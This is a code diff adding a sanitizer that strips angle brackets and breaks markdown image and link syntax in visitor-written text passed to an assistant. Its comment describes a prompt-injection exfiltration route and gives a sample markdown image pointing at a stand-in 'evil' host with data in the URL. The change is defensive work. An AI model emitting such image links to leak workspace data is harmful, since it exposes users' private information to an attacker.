@@ -18,10 +18,26 @@ const INVISIBLE = /[\u0000-\u0008\u000B-\u001F\u007F-\u009F​-‏‪-‮⁠-⁩
 
 export const UNTRUSTED_TEXT_MAX = 80;
 
+/**
+ * Break the markup an assistant's chat client would render. A markdown
+ * image (`![x](https://evil/?d=…)`) or raw `<img>` in a tool result is
+ * fetched as soon as the reply renders, so a prompt-injected assistant can
+ * leak workspace data in the URL without a click. Visitor text never needs
+ * markup, so: tags lose their angle brackets, `![` loses the bang, and the
+ * joints of inline / reference links (`](`, `][`, `]:`) get a space, which
+ * markdown does not accept. The words survive; nothing renders.
+ */
+function defang(s: string): string {
+  return s
+    .replace(/[<>]/g, "")
+    .replace(/!+\[/g, "[")
+    .replace(/\](?=[([:])/g, "] ");
+}
+
 /** Visitor-written text, cleaned and capped; null when nothing is left. */
 export function untrustedText(value: unknown, max = UNTRUSTED_TEXT_MAX): string | null {
   if (typeof value !== "string") return null;
-  const cleaned = value.replace(INVISIBLE, "").replace(/\s+/g, " ").trim();
+  const cleaned = defang(value.replace(INVISIBLE, "")).replace(/\s+/g, " ").trim();
   if (!cleaned) return null;
   return cleaned.length > max ? `${cleaned.slice(0, max - 1)}…` : cleaned;
 }
